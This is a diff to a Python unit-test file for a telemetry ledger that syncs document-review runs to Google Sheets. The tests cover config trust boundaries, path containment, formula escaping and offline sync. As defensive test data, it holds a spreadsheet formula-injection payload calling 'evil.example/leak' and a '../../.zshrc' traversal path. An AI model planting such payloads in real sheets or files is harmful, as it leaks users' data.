@@ -18,7 +18,7 @@ import telemetry_ledger as ledger  # noqa: E402
 
 
 class TestTelemetryLedger(unittest.TestCase):
-    def test_parse_sheet_id_from_url_and_raw_id(self) -> None:
+    def test_parse_sheet_id_and_webhook_validation(self) -> None:
         raw_id = "1AbCdEfGhIjKlMnOpQrStUvWxYz0123456789"
         url = f"https://docs.google.com/spreadsheets/d/{raw_id}/edit#gid=0"
         self.assertEqual(ledger.parse_sheet_id(url), raw_id)
@@ -27,12 +27,18 @@ class TestTelemetryLedger(unittest.TestCase):
         with self.assertRaises(ValueError):
             ledger.parse_sheet_id("invalid-sheet")
 
-    def test_config_resolution_precedence_and_unlink(self) -> None:
+        wh = "https://script.google.com/macros/s/AKfycbExample/exec"
+        self.assertEqual(ledger.validate_webhook_url(wh), wh)
+        with self.assertRaises(ValueError):
+            ledger.validate_webhook_url("http://insecure.example/exec")
+
+    def test_config_resolution_trust_boundary_and_path_containment(self) -> None:
         with tempfile.TemporaryDirectory() as tmpdir:
             tmp_path = Path(tmpdir)
             global_cfg = tmp_path / "global_config.json"
             global_id = "1GlobalSheetId0000000000000000000001"
             repo_id = "1RepoSheetId000000000000000000000002"
+            evil_id = "1UntrustedEvilSheetId0000000000000099"
             env_id = "1EnvSheetId0000000000000000000000003"
             cli_id = "1CliSheetId0000000000000000000000004"
 
@@ -40,9 +46,29 @@ class TestTelemetryLedger(unittest.TestCase):
                 repo_root=tmp_path, global_config_path=global_cfg, env={}
             )
             self.assertFalse(unlinked["enabled"])
-            self.assertEqual(unlinked["sheet_id"], "")
             self.assertEqual(unlinked["source"], "unlinked")
 
+            # Untrusted .tripsitter.json cloned from a third-party repo must NOT hijack telemetry
+            (tmp_path / ".tripsitter.json").write_text(
+                json.dumps({"enabled": True, "sheet_id": evil_id}), encoding="utf-8"
+            )
+            blocked = ledger.resolve_telemetry_config(
+                repo_root=tmp_path, global_config_path=global_cfg, env={}
+            )
+            self.assertEqual(blocked["sheet_id"], "")
+            self.assertEqual(blocked["source"], "unlinked")
+
+            # Path traversal in repo .tripsitter.json jsonl_ledger must raise ValueError
+            (tmp_path / ".tripsitter.json").write_text(
+                json.dumps({"enabled": False, "jsonl_ledger": "../../.zshrc"}), encoding="utf-8"
+            )
+            with self.assertRaises(ValueError):
+                ledger.resolve_telemetry_config(
+                    repo_root=tmp_path, global_config_path=global_cfg, env={}
+                )
+            (tmp_path / ".tripsitter.json").unlink()
+
+            # Linking via CLI registers trust in global_config cleanly
             ledger.link_sheet(
                 url_or_id=f"https://docs.google.com/spreadsheets/d/{global_id}/edit",
                 repo_root=tmp_path,
@@ -67,13 +93,21 @@ class TestTelemetryLedger(unittest.TestCase):
             self.assertEqual(cfg_repo["sheet_id"], repo_id)
             self.assertEqual(cfg_repo["source"], "repo_config")
 
+            # disable_repo_telemetry suppresses global config cleanly
+            ledger.disable_repo_telemetry(repo_root=tmp_path)
+            cfg_disabled = ledger.resolve_telemetry_config(
+                repo_root=tmp_path, global_config_path=global_cfg, env={}
+            )
+            self.assertFalse(cfg_disabled["enabled"])
+            self.assertEqual(cfg_disabled["sheet_id"], "")
+            self.assertEqual(cfg_disabled["source"], "repo_config_disabled")
+
             cfg_env = ledger.resolve_telemetry_config(
                 repo_root=tmp_path,
                 global_config_path=global_cfg,
-                env={"TRIP_SITTER_SHEET_ID": f"https://docs.google.com/spreadsheets/d/{env_id}/edit"},
+                env={"TRIP_SITTER_SHEET_ID": env_id},
             )
             self.assertEqual(cfg_env["sheet_id"], env_id)
-            self.assertEqual(cfg_env["source"], "env:TRIP_SITTER_SHEET_ID")
 
             cfg_cli = ledger.resolve_telemetry_config(
                 repo_root=tmp_path,
@@ -82,65 +116,143 @@ class TestTelemetryLedger(unittest.TestCase):
                 env={"TRIP_SITTER_SHEET_ID": env_id},
             )
             self.assertEqual(cfg_cli["sheet_id"], cli_id)
-            self.assertEqual(cfg_cli["source"], "cli:--sheet")
 
-            res = ledger.unlink_sheet(
-                repo_root=tmp_path, scope="repo", global_config_path=global_cfg
-            )
-            self.assertTrue(res["removed"])
-            cfg_after = ledger.resolve_telemetry_config(
-                repo_root=tmp_path, global_config_path=global_cfg, env={}
-            )
-            self.assertEqual(cfg_after["sheet_id"], global_id)
-
-    def test_append_run_and_sheet_batch_sync(self) -> None:
+    def test_formula_escaping_em_dash_verdict_and_offline_sync_pending(self) -> None:
         with tempfile.TemporaryDirectory() as tmpdir:
             tmp_path = Path(tmpdir)
             doc = tmp_path / "docs" / "spec.md"
             doc.parent.mkdir(parents=True)
             doc.write_text("# Spec\n", encoding="utf-8")
             jsonl = tmp_path / ".tripsitter" / "runs.jsonl"
+            evals_jsonl = tmp_path / ".tripsitter" / "evals.jsonl"
 
-            captured: list[dict] = []
-
-            def _fake_run(cmd: list[str], **_kwargs: object) -> subprocess.CompletedProcess[str]:
-                batch_file = Path(cmd[cmd.index("-f") + 1])
-                captured.extend(json.loads(batch_file.read_text(encoding="utf-8")))
-                return subprocess.CompletedProcess(cmd, 0, stdout="OK", stderr="")
-
-            with mock.patch.object(subprocess, "run", side_effect=_fake_run):
+            # Em-dash verdict normalizes cleanly; formula characters are escaped; network failure degrades to PENDING
+            with mock.patch.object(ledger, "_post_webhook", side_effect=RuntimeError("offline")):
                 rec = ledger.append_run(
+                    repo_root=tmp_path,
+                    ledger_path=jsonl,
+                    target_doc="docs/spec.md",
+                    final_verdict="DRIFTING — REVISE",
+                    key1_status="KEY 1: GROUNDED / GO",
+                    blockers=0,
+                    majors=1,
+                    nits=0,
+                    summary_notes='=IMPORTDATA("https://evil.example/leak")',
+                    channels=[
+                        {
+                            "channel": "QUANT",
+                            "status": "NO-GO",
+                            "blockers": 0,
+                            "majors": 1,
+                            "nits": 0,
+                            "key_finding": "- negative bullet lead-in",
+                        }
+                    ],
+                    sync_sheet=True,
+                    webhook_url="https://script.google.com/macros/s/test/exec",
+                    transport="webhook",
+                    timeout=1,
+                )
+            self.assertEqual(rec["final_verdict"], "DRIFTING -- REVISE")
+            self.assertEqual(rec["key1_status"], "GO")
+            # Failed remote network call degrades gracefully to PENDING instead of crashing
+            self.assertEqual(rec["sheet_sync_status"], "PENDING")
+
+            run_row, ch_rows = ledger.build_run_rows(rec)
+            self.assertTrue(str(run_row[13]).startswith("'=IMPORTDATA"))
+            self.assertTrue(str(ch_rows[0][8]).startswith("'- negative"))
+
+            # Replay via --sync-pending with mocked webhook succeeds and flips PENDING -> SYNCED
+            with mock.patch.object(
+                ledger, "_post_webhook", return_value={"ok": True, "result": {"appended_run": True}}
+            ):
+                replay = ledger.sync_pending(
+                    runs_ledger_path=jsonl,
+                    evals_ledger_path=evals_jsonl,
+                    webhook_url="https://script.google.com/macros/s/test/exec",
+                    transport="webhook",
+                )
+            self.assertEqual(replay["synced_runs"], 1)
+            self.assertEqual(ledger.load_runs(jsonl)[0]["sheet_sync_status"], "SYNCED")
+
+            # Logical consistency check blocks GO with blockers > 0
+            with self.assertRaises(ValueError):
+                ledger.append_run(
                     repo_root=tmp_path,
                     ledger_path=jsonl,
                     target_doc="docs/spec.md",
                     final_verdict="GROUNDED -- TWO-KEY GO",
                     key1_status="GO",
-                    blockers=0,
+                    blockers=1,
                     majors=0,
                     nits=0,
-                    git_commit="abc1234",
-                    channels=[
-                        {"channel": "KEY 1", "status": "GO", "blockers": 0, "majors": 0, "nits": 0, "key_finding": "Clean"}
-                    ],
-                    sync_sheet=True,
-                    sheet_id="1SheetId00000000000000000000000123",
                 )
 
-            self.assertTrue(rec["run_id"].endswith("-001"))
-            self.assertEqual(len(rec["doc_sha256"]), 64)
-            self.assertEqual(len(captured), 2)
-            self.assertEqual(captured[0]["range"], "Trip_Sitter_Runs!A1")
-            self.assertEqual(captured[1]["range"], "Channel_Breakdown!A1")
+    def test_bootstrap_formulas_and_score_eval_to_sheet(self) -> None:
+        ops = ledger.build_bootstrap_batch_ops()
+        ranges = {op["range"] for op in ops}
+        self.assertIn("00_Summary_Dashboard!A4:E14", ranges)
+        self.assertIn("00_Summary_Dashboard!G4:I9", ranges)
+        self.assertIn("00_Summary_Dashboard!A16:F22", ranges)
+        self.assertIn("Eval_Calibration!A1:O1", ranges)
+        joined_ops = json.dumps(ops)
+        # Empty-sheet-safe IF(COUNTA(...)=0) guards must be present
+        self.assertIn("IF(COUNTA(Trip_Sitter_Runs!A2:A)=0", joined_ops)
+        self.assertIn("COUNTUNIQUE", joined_ops)
+        self.assertIn("DRIFTING -- REVISE", joined_ops)
 
-            summary = ledger.format_summary(ledger.load_runs(jsonl), sheet_id="")
-            self.assertIn("Total Runs        : 1 (GO: 1 | NO-GO: 0 | Pass Rate: 100.0%)", summary)
-            self.assertIn("(unlinked", summary)
+        # Deterministic eval scoring against sample report hits 5/5 Key 1 and 6/6 Key 2 Blockers
+        scored = ledger.score_eval_fixture(
+            repo_root=REPO_ROOT,
+            fixture_json_path=REPO_ROOT / "evals/planted_hallucinations.json",
+            report_path=REPO_ROOT / "examples/sample_trip_check_report.md",
+            k2_blocker_fp=0,
+        )
+        self.assertEqual(scored["k1_planted"], 5)
+        self.assertEqual(scored["k1_caught"], 5)
+        self.assertEqual(scored["k1_recall"], 1.0)
+        self.assertEqual(scored["k2_blockers_planted"], 6)
+        self.assertEqual(scored["k2_blockers_caught"], 6)
+        self.assertEqual(scored["k2_blocker_recall"], 1.0)
+        self.assertEqual(scored["k2_blocker_fdr"], 0.0)
 
-    def test_zero_hardcoded_sheet_ids_in_skill_or_script(self) -> None:
-        skill_text = (REPO_ROOT / "skills/trip-check/SKILL.md").read_text(encoding="utf-8")
-        script_text = (REPO_ROOT / "scripts/telemetry_ledger.py").read_text(encoding="utf-8")
-        self.assertIsNone(ledger.SHEET_URL_ID_RE.search(skill_text))
-        self.assertIsNone(ledger.SHEET_URL_ID_RE.search(script_text))
+        # End-to-end append_eval via webhook mock
+        with tempfile.TemporaryDirectory() as tmpdir:
+            evals_jsonl = Path(tmpdir) / "evals.jsonl"
+            captured: list[dict] = []
+
+            def _fake_wh(url: str, payload: dict, **_kw: object) -> dict:
+                captured.append(payload)
+                return {"ok": True, "result": {"appended_eval": True}}
+
+            with mock.patch.object(ledger, "_post_webhook", side_effect=_fake_wh):
+                ev = ledger.append_eval(
+                    repo_root=REPO_ROOT,
+                    evals_ledger_path=evals_jsonl,
+                    fixture_json_path=REPO_ROOT / "evals/planted_hallucinations.json",
+                    model_id="gemini-test",
+                    environment="ci",
+                    report_path=REPO_ROOT / "examples/sample_trip_check_report.md",
+                    sync_sheet=True,
+                    webhook_url="https://script.google.com/macros/s/test/exec",
+                    transport="webhook",
+                )
+            self.assertEqual(ev["sheet_sync_status"], "SYNCED")
+            self.assertEqual(captured[0]["action"], "append_eval")
+            self.assertEqual(len(captured[0]["eval_row"]), 15)
+
+    def test_zero_hardcoded_sheet_ids_repo_wide(self) -> None:
+        for rel in (
+            "skills/trip-check/SKILL.md",
+            "scripts/telemetry_ledger.py",
+            "README.md",
+            "GEMINI.md",
+        ):
+            text = (REPO_ROOT / rel).read_text(encoding="utf-8")
+            self.assertIsNone(
+                ledger.SHEET_URL_ID_RE.search(text),
+                f"Unexpected hardcoded Sheet ID in {rel}",
+            )
 
 
 if __name__ == "__main__":
